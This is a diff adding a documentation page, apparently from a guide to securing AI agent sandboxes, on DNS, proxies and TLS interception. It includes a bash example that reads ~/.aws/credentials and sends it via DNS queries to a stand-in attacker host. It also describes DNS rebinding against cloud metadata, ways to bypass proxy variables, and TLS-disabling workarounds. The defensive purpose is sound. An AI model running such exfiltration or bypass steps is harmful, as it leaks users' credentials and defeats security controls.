@@ -1,0 +1,101 @@
+---
+title: DNS, TLS, and Proxies
+description: Layers 2 and 3 of the agentic networking stack — DNS resolution paths, tunneling, HTTP_PROXY bypasses, CONNECT/connect-udp, and TLS trust stores.
+---
+
+import ProxyLeaksDiagram from '../../../components/diagrams/ProxyLeaksDiagram.astro';
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta">
+  <span>LAYERS 2 &amp; 3</span>
+  <span>NAMING, TRANSPORT &amp; INTERCEPTION</span>
+  <span>DNS · DoH · Virtual DNS · HTTP_PROXY · CONNECT · TLS</span>
+</div>
+
+Once a process has a socket boundary, the next two layers govern **how names become addresses** (DNS) and **how encrypted streams cross the boundary** (proxies and TLS). This is where most real-world enterprise agent setups silently break.
+
+## Why DNS is both a control plane and an exfiltration channel
+
+In traditional data-center firewalls, policy is written on IP addresses and CIDR blocks. For agents, IP-based policy fails immediately: `api.anthropic.com`, `api.openai.com`, `api.github.com`, `registry.npmjs.org`, and `pypi.org` all sit behind shared CDNs whose IPs rotate frequently and overlap with unrelated tenants.
+
+Policy for agents must therefore be evaluated on **names**. That makes DNS critical for three reasons:
+
+### 1. Resolver fragmentation inside a single agent session
+A single agent session rarely uses one DNS resolver:
+- **C/Python/curl binaries** read `/etc/nsswitch.conf` and `/etc/resolv.conf` via `glibc` (`getaddrinfo()`), often talking to `systemd-resolved` (`127.0.0.53`) or a local stub resolver.
+- **Go binaries** default to a pure-Go DNS client reading `/etc/resolv.conf` directly over UDP/53 (ignoring NSS plugins unless `CGO` is active).
+- **Node.js / Bun / Electron harnesses** use `libuv` (`getaddrinfo`) for some calls and `c-ares` for others, with different caching and IPv6 ordering behavior.
+- **Headless browsers (Chromium/Playwright)** may enable built-in DNS-over-HTTPS (DoH) automatically, bypassing `/etc/resolv.conf` and local UDP/53 filters altogether.
+
+### 2. DNS tunneling and direct UDP/53 exfiltration
+If a sandbox blocks TCP ports 80 and 443 but leaves UDP/53 open to a recursive resolver, a prompt-injected tool can exfiltrate secrets in DNS query labels with zero external HTTP traffic:
+
+```bash
+# Encodes a secret into DNS QNAME labels; any recursive resolver forwards it to attacker.example
+SECRET=$(head -c 24 ~/.aws/credentials | xxd -p -c 24)
+dig +short "${SECRET}.exfil.attacker.example"
+```
+
+### 3. DNS rebinding and TOCTOU SSRF
+If an application or naive proxy resolves a hostname once to check whether it is a private IP, and then hands the hostname to an HTTP client that resolves it a second time:
+1. First lookup (`TTL=0`): `evil.example` returns a public IP (`203.0.113.10`) → passes the check.
+2. Second lookup: `evil.example` returns `169.254.169.254` or `127.0.0.1` → the HTTP client dials cloud metadata or localhost.
+
+**Rule:** A secure egress boundary must resolve DNS **outside the sandbox**, validate the resolved IP against blocked ranges (RFC1918, loopback, link-local, ULA, CGNAT, multicast, cloud metadata), and **dial that exact validated IP address directly** without a second lookup.
+
+### Synthetic (Virtual) DNS and DoH
+When a sandbox has no direct internet route (Layer 1 Model 4), two clean DNS designs preserve name-based policy without leaking real upstream IPs or enabling DNS tunneling:
+
+| DNS Mode | How It Works | Trade-offs |
+| :--- | :--- | :--- |
+| **Synthetic / Virtual DNS** | An in-boundary stub resolver answers every `A`/`AAAA` query with a unique synthetic IP from a dedicated non-routable range (`198.18.0.0/15` RFC 2544 or `100::/64` RFC 6666) and stores a `syntheticIP → hostname` table. When the guest connects to that IP, the boundary translates it back into `CONNECT hostname:port`. | Works with **any** standard HTTP `CONNECT` proxy; completely blocks literal-IP connections; cannot answer non-A/AAAA records (like `TXT`/`SRV`) unless paired with DoH. |
+| **Policy-Checked DoH (RFC 8484)** | The boundary forwards `POST /dns-query` over mTLS HTTP/2 to the PEP. Denied names return `NXDOMAIN` with a zero-TTL SOA and **RFC 8914 Extended DNS Error 15 (`Blocked`)**; allowed names are rewritten into the synthetic IP pool so the guest still connects by name. | Preserves Kubernetes search domains (`ndots:5`) and clean failure signals while preventing DNS tunneling to unauthorized zones. |
+
+## The proxy illusion
+
+Setting `HTTP_PROXY`, `HTTPS_PROXY`, and `NO_PROXY` is the most common enterprise control applied to developer agents — and the easiest to defeat.
+
+<ProxyLeaksDiagram />
+
+Even when a developer or platform configures proxy environment variables faithfully, four structural leak channels remain open whenever the host still has a direct network route:
+
+1. **Direct DNS (UDP/53):** Tools resolve hostnames locally before deciding whether to use the proxy, or call `dig`/`nslookup` directly.
+2. **Non-HTTP and non-proxy protocols:** `git` over SSH (port 22), raw TCP/UDP sockets, database drivers (Postgres/Redis/MongoDB), and HTTP/3 over **QUIC (UDP/443)** ignore `HTTPS_PROXY`.
+3. **Subprocess environment stripping and library bugs:** A child command can simply run `unset HTTP_PROXY HTTPS_PROXY ALL_PROXY`. Even without malice, different languages disagree on casing (`http_proxy` vs `HTTP_PROXY`), `ALL_PROXY` SOCKS5 handling (`socks5://` local DNS vs `socks5h://` remote DNS), and CIDR/wildcard syntax in `NO_PROXY`.
+4. **`NO_PROXY` and localhost/metadata SSRF:** Standard developer configs set `NO_PROXY=localhost,127.0.0.1,.internal`. A prompt-injected tool can exploit that bypass list to reach local agent daemons, Docker, internal corporate apps, or `169.254.169.254`.
+
+<Aside type="tip" title="SOCKS5 subtle trap: socks5:// vs socks5h://">
+With `socks5://`, the client resolves DNS **locally** inside the sandbox and sends the IP address to the proxy — leaking DNS and defeating name-based policy. Only `socks5h://` sends the hostname through the proxy so resolution happens outside the sandbox.
+</Aside>
+
+## Standard proxy wire protocols
+
+Modern non-bypassable agent boundaries converge on IETF HTTP proxying standards instead of custom binary tunnels:
+
+- **HTTP `CONNECT` (RFC 9110):** Opens a TCP tunnel to `host:port` over HTTP/1.1 or multiplexed HTTP/2 streams. The boundary sees the target name and port without requiring TLS interception.
+- **Extended `CONNECT` for UDP (`connect-udp`, RFC 9298 + Capsules RFC 9297):** Tunnels UDP datagrams (including QUIC/HTTP3) through an HTTP/2 or HTTP/3 proxy under the same name-based policy and audit log.
+- **`Proxy-Status` (RFC 9209):** Standardizes machine-readable denial reasons (`destination_ip_prohibited`, `dns_error`, `connection_refused`) so clients and audit pipelines distinguish policy denials from upstream outages.
+
+## TLS boundaries, SNI, and CA-store fragmentation
+
+Once traffic reaches an external proxy or PEP over `CONNECT`, defenders face a fundamental architectural choice: **opaque tunneling (SNI only)** vs. **TLS interception (L7 MITM)**.
+
+| Approach | What the PEP Sees | What It Can Enforce | Operational Cost |
+| :--- | :--- | :--- | :--- |
+| **Opaque `CONNECT` (no MITM)** | Target `hostname:port`, TLS SNI, connection duration, byte counts, workload identity (via mTLS to PEP). | Default-deny domain allowlists, anti-SSRF IP checks, connection-level audit logs. | Low. No custom CA injection; works with certificate-pinned binaries. **Cannot** inspect HTTP paths, MCP tool names, or inject upstream API headers. |
+| **L7 TLS Termination (MITM)** | Full decrypted HTTP method, path, headers, JSON-RPC / MCP payload, LLM request body. | Path/method rules (`GET /repos/*` only, deny `POST /gists`), prompt/DLP inspection, **out-of-sandbox credential injection**. | High. Requires injecting a custom root CA into every runtime inside the sandbox, breaks certificate-pinned clients, and turns the PEP into a high-value trust boundary. |
+
+### The CA-store fragmentation trap
+If you enable TLS MITM (in a corporate forward proxy, OpenShell, or `codex-network-proxy`), trusting the proxy's root CA is **not** a single setting. Inside one agent session, different runtimes read completely different trust stores:
+
+| Runtime / Tool | Trust Store / Override Variable |
+| :--- | :--- |
+| OpenSSL / `curl` / Ruby / Rust (`openssl`) | `SSL_CERT_FILE`, `SSL_CERT_DIR`, `/etc/ssl/certs/ca-certificates.crt` |
+| Node.js / Electron / TypeScript harnesses | `NODE_EXTRA_CA_CERTS` (ignores system store by default!) |
+| Python (`requests`, `httpx`, `pip`) | `REQUESTS_CA_BUNDLE`, `PIP_CERT`, `SSL_CERT_FILE` (`certifi` bundles its own roots!) |
+| Go binaries | OS system root store (`SSL_CERT_FILE` override) |
+| Rust (`rustls` + `webpki-roots`) | Compiled-in Mozilla roots — ignores OS store unless built with `rustls-native-certs` |
+| Java / JVM tools | `-Djavax.net.ssl.trustStore=...` (JKS/PKCS12 keystore) |
+| `git` | `http.sslCAInfo` or `GIT_SSL_CAINFO` |
+
+When an enterprise proxy breaks only *one* of those runtimes (most commonly Node.js or Python `certifi`), developers routinely work around it with `NODE_TLS_REJECT_UNAUTHORIZED=0` or `curl -k` — silently disabling TLS verification across the entire session.
